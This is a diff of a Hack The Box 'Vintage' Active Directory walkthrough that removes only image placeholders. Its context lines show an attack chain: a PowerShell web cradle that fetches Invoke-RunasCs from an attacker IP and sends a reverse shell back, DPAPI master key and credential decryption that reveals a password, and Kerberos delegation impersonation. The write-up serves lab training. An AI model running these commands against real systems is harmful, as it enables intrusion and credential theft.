@@ -177,7 +177,6 @@ Normally, machine account passwords are long, random, and rotated automatically.
 
 The group that causes this is **Pre-Windows 2000 Compatible Access**. Its members include `Authenticated Users`, so any domain user can see the accounts in it.
 
-![BloodHound showing FS01 in the PRE-WINDOWS 2000 COMPUTERS group]
 
 ### Step 4: Test the Default Password
 
@@ -452,7 +451,6 @@ ForceProfile
 ```
 
 Use a web cradle and setup your netcat as well , steps are listed below as well
-![alt text](image-1.png)
 
 
 
@@ -488,7 +486,6 @@ iex (new-object net.webclient).DownloadString('http://10.10.14.148/Invoke-RunasC
 - `-Remote 10.10.14.148:9001` sends the new process's output to our listener.
 - `-ForceProfile` loads the user's profile, so the environment looks normal.
 
-![Invoke-RunasCs launched from Evil-WinRM, and the listener receiving the shell]
 
 **Result:** A fully interactive PowerShell as `C.Neri` on your listener.
 
@@ -532,7 +529,6 @@ List the Protect folder:
 ls -Force C:\Users\C.Neri\AppData\Roaming\Microsoft\Protect\S-1-5-21-4024337825-2033394866-2055507597-1115
 ```
 
-![Protect folder listing and base64 output]
 
 The `Preferred` file tells DPAPI which master key is current. The master key files are GUID-named files in the same folder.
 
@@ -563,8 +559,6 @@ echo '<base64 of 99cf4a1a-a552-4cf7-a8d7-aca2d6f7339b>' | base64 -d > 99cf4a1a-a
 echo '<base64 of 4dbf04d8-529b-4b4c-b4ae-8e875e4fe847>' | base64 -d > 4dbf04d8-529b-4b4c-b4ae-8e875e4fe847
 ```
 
-![Decoding the files on Kali]
-
 > **Note:** The master key GUID in the lab screenshots is `99cf4a1a-...`, but the reference writeup shows `99cf41a3-...`. Check the GUID against your own directory listing.
 
 ### Step 21: Decrypt the Master Key
@@ -578,7 +572,6 @@ Decrypted key with User Key (MD4 protected)
 Decrypted key: 0xf8901b2125dd10209da9f66562df2e68e89a48cd0278b48a37f510df01418e68b283c61707f3935662443d81c0d352f1bc8055523bf65b2d763191ecd4e525a
 ```
 
-![impacket-dpapi masterkey output]
 
 **Breaking it down:**
 - `masterkey` tells impacket to decrypt a master key file.
@@ -587,7 +580,6 @@ Decrypted key: 0xf8901b2125dd10209da9f66562df2e68e89a48cd0278b48a37f510df01418e6
 
 The second master key (`4dbf04d8-...`) decrypts the same way, but the credential uses the first one.
 
-![impacket-dpapi masterkey output for the second key]
 
 ### Step 22: Decrypt the Credential
 
@@ -606,7 +598,6 @@ Username    : vintage\c.neri_adm
 Unknown     : Uncr4ck4bl3P4ssW0rd0312
 ```
 
-![impacket-dpapi credential output]
 
 **Result:** `c.neri_adm:Uncr4ck4bl3P4ssW0rd0312`
 
@@ -643,7 +634,6 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u c.neri
 entryAlreadyExists ... The specified account name is already a member of the group.
 ```
 
-![bloodyAD error showing existing membership]
 
 **Lesson:** Check membership before adding. The `entryAlreadyExists` error is harmless, but it tells you the group membership is already in place.
 
@@ -690,7 +680,6 @@ kinit -f 'fs01$'
 klist
 ```
 
-![FS01$ added to DelegatedAdmins, kinit/klist, and getST for Administrator]
 
 ### Step 26: Try Administrator First
 
@@ -712,7 +701,6 @@ getST.py -spn 'cifs/DC01.vintage.htb' -impersonate 'L.Bianchi_adm' 'vintage.htb/
 export KRB5CCNAME=L.Bianchi_adm@cifs_DC01.vintage.htb@VINTAGE.HTB.ccache
 ```
 
-![getST for L.BIANCHI_ADM and the evil-winrm session]
 
 **Why not Administrator:** The reference writeup tried Administrator through the WMI and SMB path and got `STATUS_LOGON_TYPE_NOT_GRANTED`. That error means the account doesn't have the logon right for the type requested. Impersonating `L.Bianchi_adm` avoids the restriction.
 
